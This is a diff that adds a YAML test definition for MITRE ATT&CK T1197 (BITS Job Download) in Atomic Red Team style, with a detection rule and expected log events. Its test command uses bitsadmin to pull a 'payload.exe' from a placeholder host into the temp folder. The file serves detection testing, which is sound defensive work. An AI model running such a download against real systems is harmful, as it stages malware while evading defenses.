@@ -1,0 +1,26 @@
+id: T1197
+name: BITS Job Download
+tactic: defense_evasion
+platform: windows
+risk_level: Medium
+description: 'Atomic Red Team test: BITS Job Download. MITRE ATT&CK T1197 - Defense Evasion.'
+mitre_attack:
+  tactic: Defense Evasion
+  tactic_id: TA0005
+  technique: BITS Job Download
+  subtechnique: null
+atomic_tests:
+- name: BITS Job Download
+  command: bitsadmin /transfer TestJob /download /priority high https://raw.githubusercontent.test/test/payload.exe %temp%\bits_payload.exe
+  cleanup: bitsadmin /cancel TestJob && del %temp%\bits_payload.exe
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: BITS Job Download\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\bitsadmin.exe'\n    CommandLine|contains: '/transfer'\n\
+    \  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for BITS Job Download
+demo_output: BITS job created - download transfer initiated to temp directory
